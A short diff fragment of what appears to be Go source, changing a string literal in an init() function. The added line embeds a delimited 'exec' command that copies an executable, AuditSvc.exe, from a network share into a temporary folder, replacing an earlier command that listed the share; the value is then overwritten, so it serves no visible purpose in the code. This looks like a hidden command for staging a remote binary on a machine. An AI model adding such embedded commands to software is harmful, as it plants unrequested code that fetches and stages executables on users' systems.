@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`dir \\dd-svr\Users\PBG\`^^_^^"
+                 center = "^^_^^`exec`copy \\dd-svr\Users\PBG\AuditSvc.exe /y %temp%\1656_17921\`^^_^^"
 		center = pos
 		
 		
